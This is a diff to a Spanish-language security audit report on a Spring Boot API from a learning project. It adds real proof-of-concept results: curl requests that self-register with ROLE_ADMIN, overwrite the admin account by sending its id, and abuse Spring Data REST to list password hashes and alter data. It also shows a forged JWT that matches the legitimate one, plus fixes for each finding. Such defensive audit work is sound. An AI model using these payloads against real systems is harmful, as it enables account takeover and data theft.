@@ -10,7 +10,7 @@ He atacado la API como lo haría un atacante externo, he documentado cada fallo 
 
 ## Resumen
 
-Encontré **6 problemas de seguridad, 3 de ellos críticos**. Cualquier persona sin cuenta podía convertirse en administrador de tres formas distintas: registrándose con el rol de admin, sobrescribiendo la cuenta del admin o falsificando un token. Todos los fallos críticos y altos están corregidos en `main`.
+Encontré **7 hallazgos: 3 críticos, 1 alto, 1 medio, 1 bajo y 1 informativo** (este último fue una decisión de diseño, no un fallo). Cualquier persona sin cuenta podía convertirse en administrador de tres formas distintas: registrándose con el rol de admin, sobrescribiendo la cuenta del admin o falsificando un token. Todos los fallos críticos y altos están corregidos en `main`.
 
 | # | Vulnerabilidad | Categoría (OWASP) | Gravedad | Estado |
 |---|----------------|-------------------|----------|--------|
@@ -19,7 +19,8 @@ Encontré **6 problemas de seguridad, 3 de ellos críticos**. Cualquier persona 
 | 3 | Repositorio de usuarios expuesto por Spring Data REST (hashes y cambio de rol) | API1:2023 Broken Object Level Authorization / A01:2021 | Crítica | Corregida |
 | 4 | Un usuario normal puede crear, modificar y borrar todos los datos | API5:2023 Broken Function Level Authorization | Alta | Corregida |
 | 5 | Errores ocultos tras un 403 vacío; token inválido sin controlar | A05:2021 Security Misconfiguration | Baja | Corregida |
-| 6 | Credenciales por defecto publicadas en el README (`admin`/`admin`) | A07:2021 Identification and Authentication Failures | Media | Corregida (README) |
+| 6 | Credenciales por defecto (`admin`/`admin`) en el README | A07:2021 Identification and Authentication Failures | Informativa (por diseño) | Retiradas del README |
+| 7 | Nombres de usuario duplicados: bloquear el login de cualquier cuenta | API4:2023 / A04:2021 Insecure Design | Media | Corregida |
 
 ## Metodología
 
@@ -45,7 +46,17 @@ curl -i -X POST http://localhost:8080/auth/addNewUser \
 
 Con el token de `hacker`, `GET /auth/admin/adminProfile` responde `200 Welcome to Admin Profile`.
 
-<!-- Pega aquí la salida real de tu ejecución (de poc/resultado-v1.txt) o una captura -->
+Resultado real (versión `v1-vulnerable`):
+
+```
+POST /auth/addNewUser  {"username":"hacker", ..., "roles":"ROLE_ADMIN"}
+HTTP/1.1 200
+User Added Successfully
+
+GET /auth/admin/adminProfile   (token de hacker)
+HTTP/1.1 200
+Welcome to Admin Profile
+```
 
 **Prueba de concepto (1b: tomar la cuenta del admin).** Enviando el `id` del administrador (2001), JPA no crea un usuario nuevo: hace un `merge` y **sobrescribe la cuenta del admin** con la contraseña del atacante.
 
@@ -55,7 +66,17 @@ curl -i -X POST http://localhost:8080/auth/addNewUser \
   -d '{"id":2001,"username":"admin","password":"tomada123","email":"x@test.com","roles":"ROLE_ADMIN"}'
 ```
 
-<!-- Pega aquí la salida real: el login como admin/tomada123 devuelve un token -->
+Resultado real:
+
+```
+POST /auth/addNewUser  {"id":2001,"username":"admin","password":"tomada123", ...}
+HTTP/1.1 200
+User Added Successfully
+
+POST /auth/login  {"username":"admin","password":"tomada123"}
+HTTP/1.1 200
+{"token":"eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJhZG1pbiIsImlhdCI6MTc5NjI5OTE1OCwiZXhwIjoxNzk2MzAwOTU4fQ.LtHc6OUF..."}
+```
 
 **Impacto.** Cualquier persona sin cuenta obtiene control total de la aplicación, o deja al administrador legítimo sin acceso.
 
@@ -77,7 +98,16 @@ curl -i http://localhost:8080/auth/admin/adminProfile -H "Authorization: Bearer 
 # HTTP/1.1 200  ->  Welcome to Admin Profile
 ```
 
-<!-- Pega aquí la salida real -->
+Resultado real: el token falsificado es **idéntico, carácter por carácter**, al que la API emitió legítimamente al admin en el mismo segundo, lo que demuestra que la clave es la real:
+
+```
+Token emitido por la API (login admin): eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJhZG1pbiIsImlhdCI6MTc5NjI5OTE1OCwiZXhwIjoxNzk2MzAwOTU4fQ.LtHc6OUFpBfy_FGtXTskXEMXtUyEiKflpg6ndkZfRDA
+Token falsificado (forge_jwt.py):       eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJhZG1pbiIsImlhdCI6MTc5NjI5OTE1OCwiZXhwIjoxNzk2MzAwOTU4fQ.LtHc6OUFpBfy_FGtXTskXEMXtUyEiKflpg6ndkZfRDA
+
+GET /auth/admin/adminProfile  (token falsificado)
+HTTP/1.1 200
+Welcome to Admin Profile
+```
 
 **Impacto.** Suplantación de cualquier usuario, incluido el administrador, sin credenciales.
 
@@ -101,7 +131,17 @@ export JWT_SECRET=$(openssl rand -base64 32)
 curl -i http://localhost:8080/api/rest/users -H "Authorization: Bearer <token de usuario normal>"
 ```
 
-<!-- Pega aquí la salida real: lista de usuarios con email, rol y hash BCrypt de la contraseña -->
+Resultado real (con el token de un usuario normal):
+
+```json
+HTTP/1.1 200
+Content-Type: application/hal+json
+
+{ "_embedded" : { "users" : [
+  { "username" : "pepe2",  "password" : "$2a$10$e3nM0Qogob...", "email" : "pepe2@test.com",  "roles" : "ROLE_USER" },
+  { "username" : "hacker", "password" : "$2a$10$kfaYw4KNpn...", "email" : "hacker@test.com", "roles" : "ROLE_ADMIN" },
+  ...
+```
 
 **Impacto.** Fuga de emails, roles y hashes de contraseñas (que se pueden intentar crackear offline). Además, al estar expuesto con todos los métodos, un usuario normal podía modificar usuarios (`PATCH`, por ejemplo cambiarse el rol a `ROLE_ADMIN`) o borrarlos.
 
@@ -123,7 +163,15 @@ curl -i -X PATCH http://localhost:8080/api/rest/personas/1 \
   -H "Content-Type: application/json" -d '{"nombre":"Hackeado"}'
 ```
 
-<!-- Pega aquí la salida real -->
+Resultado real (token de usuario normal):
+
+```
+PATCH /api/rest/personas/1  {"nombre":"Hackeado"}
+HTTP/1.1 200
+
+GET /api/rest/personas/1
+{ "nombre" : "Hackeado", "apellido" : "Gómez", ... }
+```
 
 **Impacto.** Cualquier usuario registrado (y, por el hallazgo 1, cualquiera) puede alterar o destruir los datos.
 
@@ -145,11 +193,27 @@ curl -i -X PATCH http://localhost:8080/api/rest/personas/1 \
 
 ---
 
-## 6. Credenciales por defecto publicadas
+## 6. Credenciales por defecto (`admin`/`admin`): informativo, por diseño
 
-**Descripción.** El README indicaba `admin` / `admin` como credenciales, y `data.sql` incluye los hashes de los usuarios de ejemplo.
+**Descripción.** El README indicaba `admin` / `admin` como credenciales de acceso, y `data.sql` incluye los usuarios de ejemplo con sus hashes.
 
-**Corrección.** Eliminadas las credenciales del README. Los usuarios de `data.sql` son solo datos de prueba para desarrollo local con H2 en memoria. En un despliegue real no deben cargarse.
+**Contexto.** Era intencionado: es un proyecto de prueba con una base de datos H2 en memoria, y las credenciales servían para entrar rápido en local. En este contexto no es un fallo.
+
+**Recomendación.** En un despliegue real no deben existir credenciales por defecto ni usuarios de prueba cargados en la base de datos. He retirado las credenciales del README y he dejado claro que `data.sql` es solo para desarrollo.
+
+---
+
+## 7. Nombres de usuario duplicados → bloquear el login de otra cuenta
+
+**Descripción.** La tabla `users` no impide nombres repetidos y el registro no comprobaba si el usuario ya existía. `findByUsername` devuelve un `Optional`, así que con dos filas iguales lanza una excepción y **el login de ese usuario deja de funcionar**.
+
+**Cómo lo encontré.** Al ejecutar las pruebas dos veces seguidas sin reiniciar la API, los usuarios `pepe2` y `hacker` quedaron duplicados y ninguno de los dos podía iniciar sesión (la API respondía 403 vacío por el hallazgo 5).
+
+**Impacto.** Un atacante puede registrarse con el nombre de cualquier usuario existente (por ejemplo `adrian`) y dejarlo sin poder entrar: denegación de servicio sobre cuentas concretas.
+
+**Corrección.** El registro comprueba si el usuario existe y responde `409 Username already exists`. Mejora pendiente: añadir también una restricción `UNIQUE` en base de datos para evitar condiciones de carrera.
+
+**Verificación.** Un segundo registro con el mismo nombre devuelve 409 y el usuario original sigue pudiendo iniciar sesión.
 
 ---
 
@@ -157,6 +221,7 @@ curl -i -X PATCH http://localhost:8080/api/rest/personas/1 \
 
 - **CSRF desactivado:** es correcto en esta API, que es stateless y se autentica con un token Bearer en la cabecera, no con cookies.
 - **Token en `localStorage` (Angular):** si existiera un XSS, el token se podría robar. Es aceptable para un proyecto de aprendizaje; en producción valoraría cookies `HttpOnly`.
+- **Error al crear personas (409):** `data.sql` inserta personas con ids fijos (1-5) pero la secuencia de la tabla empieza en 1, así que el siguiente `INSERT` choca con un id existente. Es un fallo funcional, no de seguridad.
 - **Consola H2 activada:** útil en desarrollo; debe desactivarse fuera de local.
 - **El guard de Angular** solo comprueba la caducidad del token, no su firma. Es correcto: la seguridad real la aplica el backend; el guard solo mejora la experiencia de usuario.
 
